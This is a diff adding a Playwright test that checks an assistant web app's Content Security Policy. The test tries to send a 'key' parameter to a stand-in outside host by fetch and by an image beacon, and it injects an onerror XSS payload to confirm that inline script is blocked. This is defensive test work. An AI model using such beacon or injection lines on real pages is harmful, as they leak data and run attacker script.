@@ -193,3 +193,31 @@ test('what the assistant remembers and its ideas: listed in Settings, to change,
   await expect(page.locator('[data-memory]')).toHaveCount(1);
   await expect.poll(async () => (await ui.saved()).state.memory.map((m) => m.text)).toEqual(['“brg” means the bridge']);
 });
+
+test('the page can’t send anything anywhere but Anthropic, or run a script written into it', async ({ page, ui, pageErrors }) => {
+  pageErrors.allow(/Content Security Policy|Refused to|Failed to fetch/i);
+  const sent = [];
+  await page.route('https://elsewhere.example/**', (route) => { sent.push(route.request().url()); return route.fulfill({ body: 'ok' }); });
+  await mockApi(page);
+  await ui.start();
+  const tried = await page.evaluate(async () => {
+    const out = {};
+    out.fetch = await fetch('https://elsewhere.example/?key=1').then(() => 'sent', () => 'refused');
+    out.beacon = await new Promise((resolve) => {
+      const img = new Image();
+      img.onload = img.onerror = () => resolve('done');
+      img.src = 'https://elsewhere.example/pixel.png?key=1';
+    });
+    const el = document.createElement('div');
+    document.body.append(el);
+    el.innerHTML = '<img src="nope" onerror="window.ranIt = true">';
+    await new Promise((r) => setTimeout(r, 300));
+    out.script = !!window.ranIt;
+    return out;
+  });
+  expect(tried).toEqual({ fetch: 'refused', beacon: 'done', script: false });
+  expect(sent).toEqual([]);
+  await connect(page); // the assistant still works
+  await page.locator('[data-suggest]').first().click();
+  await expect(page.locator('.changes li')).toHaveCount(2);
+});
